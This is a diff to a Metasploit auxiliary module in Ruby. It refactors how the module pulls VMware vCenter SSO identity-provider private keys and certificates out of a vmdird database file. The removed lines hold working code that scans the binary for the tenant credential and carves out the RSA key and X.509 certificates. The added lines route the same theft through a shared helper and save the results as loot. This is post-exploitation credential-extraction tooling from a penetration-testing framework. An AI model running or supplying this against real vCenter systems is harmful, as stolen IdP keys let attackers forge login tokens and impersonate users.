@@ -6,6 +6,7 @@
 require 'metasploit/framework/credential_collection'
 
 class MetasploitModule < Msf::Auxiliary
+  include Msf::Exploit::Remote::HTTP::VmwareVcenter::Database
   include Msf::Auxiliary::Report
 
   def initialize(info = {})
@@ -120,90 +121,20 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def extract_idp_cert
-    sts_pem = nil
-    unless (bytes = read_mdb_sts_block(vmdir_file, datastore['MDB_CHUNK_SIZE'], datastore['MDB_STARTING_OFFSET']))
-      fail_with(Msf::Exploit::Failure::NoTarget, "Invalid vmdird database '#{vmdir_file}': unable to locate TenantCredential-1 in binary stream")
+    credentials = vcenter_sts_credentials(
+      vmdir_file, chunk_size: datastore['MDB_CHUNK_SIZE'], offset: datastore['MDB_STARTING_OFFSET']
+    )
+    [
+      ['idp', credentials[:key].to_pem, 'SSO_STS_IDP.key', 'vCenter SSO IdP private key'],
+      ['idp', credentials[:certificate].to_pem, 'SSO_STS_IDP.pem', 'vCenter SSO IdP certificate'],
+      ['vmca', credentials[:ca_certificate].to_pem, 'VMCA_ROOT.pem', 'vCenter VMCA root certificate']
+    ].each do |type, pem, filename, description|
+      path = store_loot(type, 'PEM', loot_host, pem, filename, description)
+      print_good("#{filename}: #{path}")
     end
-    idp_key = get_sts_key(bytes)
-    idp_key_pem = idp_key.to_pem.to_s
-    get_sts_pem(bytes).each do |stscert|
-      idp_cert_pem = stscert.to_pem.to_s
-      case stscert.check_private_key(idp_key)
-      when true # Private key associates with public cert
-        sts_pem = "#{idp_key_pem}#{idp_cert_pem}"
-        p = store_loot('idp', 'PEM', loot_host, idp_key_pem, 'SSO_STS_IDP.key', 'vCenter SSO IdP private key')
-        print_good("SSO_STS_IDP key: #{p}")
-        p = store_loot('idp', 'PEM', loot_host, idp_cert_pem, 'SSO_STS_IDP.pem', 'vCenter SSO IdP certificate')
-        print_good("SSO_STS_IDP cert: #{p}")
-      when false # Private key does not associate with this cert (VMCA root)
-        p = store_loot('vmca', 'PEM', loot_host, idp_cert_pem, 'VMCA_ROOT.pem', 'vCenter VMCA root certificate')
-        print_good("VMCA_ROOT cert: #{p}")
-      end
-    end
-    unless sts_pem # We were unable to link a public and private key together
-      fail_with(Msf::Exploit::Failure::NoTarget, 'Unable to associate IdP certificate and private key')
-    end
-  end
-
-  def read_mdb_sts_block(file_name, chunk_size, offset)
-    bytes = nil
-    file = File.open(file_name, 'rb')
-    while offset <= file.size - chunk_size
-      buf = File.binread(file, chunk_size, offset + 1)
-      if buf.match?(/cn=tenantcredential-1/i) && buf.match?(/[\x30\x82](.{2})[\x30\x82]/n) && buf.match?(/[\x30\x82](.{2})[\x02\x01\x00]/n)
-        target_offset = offset + buf.index(/cn=tenantcredential-1/i) + 1
-        bytes = File.binread(file, chunk_size * 2, target_offset)
-        break
-      end
-      offset += chunk_size
-    end
-    bytes
-  rescue StandardError => e
-    fail_with(Msf::Exploit::Failure::Unknown, "Exception in #{__method__}: #{e.message}")
-  ensure
-    file.close
-  end
-
-  def read_der(bytes)
-    der_len = (bytes[2..3].unpack('H*').first.to_i(16) + 4).to_i
-    unless der_len <= bytes.length - 1
-      fail_with(Msf::Exploit::Failure::Unknown, 'Malformed DER: byte length exceeds working buffer size')
-    end
-    bytes[0..der_len - 1]
-  end
-
-  def get_sts_key(bytes)
-    working_offset = bytes.unpack('H*').first.index(/3082[0-9a-f]{4}020100/) / 2 # PKCS1 magic bytes
-    byte_len = bytes.length - working_offset
-    key_bytes = read_der(bytes[working_offset, byte_len])
-    key_b64 = Base64.strict_encode64(key_bytes).scan(/.{1,64}/).join("\n")
-    key_pem = "-----BEGIN PRIVATE KEY-----\n#{key_b64}\n-----END PRIVATE KEY-----"
-    vprint_status("key_pem:\n#{key_pem}")
-    OpenSSL::PKey::RSA.new(key_pem)
-  rescue OpenSSL::PKey::PKeyError
-    # fail_with(Msf::Exploit::Failure::NoTarget, 'Failure during extract of PKCS#1 RSA private key')
-    print_error('Failure during extract of PKCS#1 RSA private key')
-  end
-
-  def get_sts_pem(bytes)
-    idp_certs = []
-    working_offset = bytes.unpack('H*').first.index(/3082[0-9a-f]{4}3082/) / 2 # x509v3 magic bytes
-    byte_len = bytes.length - working_offset
-    working_bytes = bytes[working_offset, byte_len]
-    [4, 8].each do |offset|
-      der_bytes = read_der(working_bytes)
-      der_b64 = Base64.strict_encode64(der_bytes).scan(/.{1,64}/).join("\n")
-      der_pem = "-----BEGIN CERTIFICATE-----\n#{der_b64}\n-----END CERTIFICATE-----"
-      vprint_status("der_pem:\n#{der_pem}")
-      idp_certs << OpenSSL::X509::Certificate.new(der_pem)
-      next_offset = working_offset + der_bytes.length + offset - 1
-      working_offset = next_offset
-      byte_len = bytes.length - working_offset
-      working_bytes = bytes[working_offset, byte_len]
-    end
-    idp_certs
-  rescue OpenSSL::X509::CertificateError
-    # fail_with(Msf::Exploit::Failure::NoTarget, 'Failure during extract of x509v3 certificate')
-    print_error('Failure during extract of x509v3 certificate')
+    nil
+  rescue Msf::Exploit::Remote::HTTP::VmwareVcenter::Error => e
+    elog('vCenter STS credential extraction failed', error: e)
+    fail_with(Msf::Exploit::Failure::NoTarget, e.message)
   end
 end
